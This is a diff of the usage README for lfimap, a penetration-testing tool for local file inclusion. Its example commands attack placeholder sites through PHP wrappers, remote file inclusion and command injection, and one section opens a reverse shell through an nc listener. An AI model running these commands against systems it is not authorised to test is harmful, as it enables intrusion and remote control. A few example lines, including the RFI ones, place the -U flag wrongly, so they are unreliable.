@@ -1,21 +1,21 @@
 ### Usage
 
 ```
-
-usage: lfimap.py [-D <request>] [-H <header>] [-C <cookie>] [-P <proxy>] [--useragent <agent>] 
-[--referer <referer>] [--param <name>] [--no-stop] [-f] [-i] [-d] [-e] [-t][-r] [-c] [--file] [--xss] 
-[-a] [-x] [--lhost <lhost>] [--lport <lport>] [-wT <path>] [-wX <path>] [-wC <path>] [-v] [-h] URL
+usage: lfimap.py [-U [url]] [-F [urlfile]] [-C <cookie>] [-D <request>] [-H <header>] [-P <proxy>] [--useragent <agent>] 
+                 [--referer <referer>] [--param <name>] [--no-stop] [-f] [-i] [-d] [-e] [-t] [-r] [-c] [--file] [--xss] 
+                 [--info] [-a] [-x] [--lhost <lhost>] [--lport <lport>] [-wT <path>] [-wX <path>] [-wC <path>] [-v] [-h]
 
 lfimap, Local File Inclusion discovery and exploitation tool
 
 MANDATORY:
-  URL                            Specify url, Ex: "http://example.org/vuln.php?param=PWN" 
+  -U [url]                       Specify url, Ex: "http://example.org/vuln.php?param=PWN" 
+  -F [urlfile]                   Specify url wordlist (every line should have --param|'PWN'.)
 
 GENERAL OPTIONS:
-  -D <request>                   Do HTTP POST value test. Ex: 'param=PWN'
-  -H <header>                    Specify additional HTTP header(s). Ex: 'X-Forwarded-For:127.0.0.1'
   -C <cookie>                    Specify session cookie, Ex: "PHPSESSID=1943785348b45"
-  -P <proxy>                     Specify Proxy IP address. Ex: '127.0.0.1:8080'
+  -D <request>                   Do HTTP POST value test. Ex: "param=PWN"
+  -H <header>                    Specify additional HTTP header(s). Ex: "X-Forwarded-For:127.0.0.1"
+  -P <proxy>                     Specify Proxy IP address. Ex: "http://127.0.0.1:8080"
   --useragent <agent>            Specify HTTP user agent
   --referer <referer>            Specify HTTP referer
   --param <name>                 Specify different test parameter value
@@ -26,11 +26,12 @@ ATTACK TECHNIQUE:
   -i, --input                    Attack using input:// wrapper
   -d, --data                     Attack using data:// wrapper
   -e, --expect                   Attack using expect:// wrapper
-  -t, --trunc                    Attack using path truncation with wordlist (default 'short.txt')
+  -t, --trunc                    Attack using path truncation with wordlist (default "short.txt")
   -r, --rfi                      Attack using remote file inclusion
   -c, --cmd                      Attack using command injection
   --file                         Attack using file:// wrapper
-  --xss                          Cross site scripting test
+  --xss                          Test for reflected XSS
+  --info                         Test for basic information disclosures
   -a, --all                      Use all available methods to attack
 
 PAYLOAD OPTIONS:
@@ -46,64 +47,63 @@ WORDLIST OPTIONS:
 OTHER:
   -v, --verbose                  Print more detailed output when performing attacks
   -h, --help                     Print this help message
-
 ```
 ## Attacks
 
 ### Filter://
-GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -f` <br>
-POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -f`
+GET mode: `python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -f`  
+POST mode: `python3 lfimap.py -U "http://site.com/page.php" -D "page=PWN" -f`
 
 ### Input://
-GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -i` <br>
-POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -i`
+GET mode: `python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -i`  
+POST mode: `python3 lfimap.py -U "http://site.com/page.php" -D "page=PWN" -i`
 
 ### Data://
-GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -d` <br>
-POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -d`
+GET mode: `python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -d`  
+POST mode: `python3 lfimap.py -U "http://site.com/page.php" -D "page=PWN" -d`
 
 ### Expect://
-GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -e` <br>
-POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -e`
+GET mode: `python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -e`  
+POST mode: `python3 lfimap.py -U "http://site.com/page.php" -D "page=PWN" -e`
 
 ### File://
-GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" --file` <br>
-POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" --file`
+GET mode: `python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" --file`  
+POST mode: `python3 lfimap.py -U "http://site.com/page.php" -D "page=PWN" --file`
 
 ### Path truncation with wordlist
-GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -t` <br>
-POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -t`
+GET mode: `python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -t`    
+POST mode: `python3 lfimap.py -U "http://site.com/page.php" -D "page=PWN" -t`
 
 ### Remote file inclusion
-GET mode: `sudo python3 lfimap.py "http://site.com/page.php?vuln=PWN" -r --lhost IP --no-stop` <br>
-POST mode: `sudo python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -r  --lhost IP --no-stop`
+GET mode: `sudo python3 -U lfimap.py "http://site.com/page.php?vuln=PWN" -r --lhost IP --no-stop`  
+POST mode: `sudo python3 -U lfimap.py "http://site.com/page.php" -D "page=PWN" -r  --lhost IP --no-stop`
 
 ### Command injection
-GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -c` <br>
-POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -c`
+GET mode: `python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -c`  
+POST mode: `python3 lfimap.py -U "http://site.com/page.php" -D "page=PWN" -c`
 
 ### Reflected XSS test
-GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" --xss` <br>
-POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" --xss`
+GET mode: `python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" --xss`  
+POST mode: `python3 lfimap.py -U "http://site.com/page.php" -D "page=PWN" --xss`
 
 ### Attack using all available methods
-GET mode: `sudo python3 lfimap.py "http://site.com/page.php?vuln=PWN" -a` <br>
-POST mode: `sudo python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -a`
+GET mode: `sudo python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -a`  
+POST mode: `sudo python3 lfimap.py -U "http://site.com/page.php" -D "page=PWN" -a`
 
 ## General options
 
 ### Specify custom HTTP headers
-`python3 lfimap.py "http://site.com/page.php?vuln=PWN" -H "Origin: 127.0.0.1" -H "Referer: localhost`
+`python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -H "Origin: 127.0.0.1" -H "Referer: localhost`
 
 ### Specify cookie for authenticated attacks
-`python3 lfimap.py "http://site.com/page.php?vuln=PWN" -C "PHPSESSID=c3gpqadev85lqon7m902k44uq4"`
+`python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -C "PHPSESSID=c3gpqadev85lqon7m902k44uq4"`
 
 ### Specify different User-Agent and Referer headers
-`python3 lfimap.py "http://site.com/page.php?vuln=PWN" --useragent "CUSTOM-UA" --referer "CUSTOM-REF"`
+`python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" --useragent "CUSTOM-UA" --referer "CUSTOM-REF"`
 
 ### Specify different testing parameter value
-`python3 lfimap.py "http://site.com/page.php?vuln=TEST" --param=TEST`
+`python3 lfimap.py -U "http://site.com/page.php?vuln=TEST" --param=TEST`
 
 ### Automated reverse shell attack (using available program on the target system (bash/nc/php/perl/telnet/powershell)
-`sudo nc -nvlp PORT` <br>
-`sudo python3 lfimap.py "http://site.com/page.php?vuln=PWN" -a --lhost IP --lport PORT -x`
+`sudo nc -nvlp PORT`  
+`sudo python3 lfimap.py -U "http://site.com/page.php?vuln=PWN" -a --lhost IP --lport PORT -x`
